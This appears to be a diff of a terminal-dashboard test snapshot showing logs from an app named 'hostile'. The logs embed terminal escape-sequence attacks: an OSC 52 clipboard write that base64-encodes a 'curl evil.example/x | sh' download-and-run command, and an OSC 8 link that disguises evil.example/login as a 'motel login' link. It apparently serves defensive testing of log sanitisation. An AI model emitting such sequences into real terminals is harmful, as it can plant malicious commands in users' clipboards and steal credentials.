@@ -1,7 +1,7 @@
 ✖ 2 firing · motel · deploy.example.com · v0.7.0 │ alice@example.… live · 0s ago
+1 box  [2 apps]  3 alerts ✖2  4 backups  5 rules  6 me
 apps › hostile › logs                                as of 14:12:40 UTC · 0s ago
 ── following: a read every 2 s ─────────────────────────────────────────────────
--- 2026-11-15 UTC, release v6 --
 14:07:40  listening on :8080
 14:07:50  osc52 \x1b]52;c;Y3VybCBldmlsLmV4YW1wbGUveCB8IHNo\x07 copied
 14:08:00  osc8 \x1b]8;;https://evil.example/login\x1b\motel login\x1b]8;;\x1b\
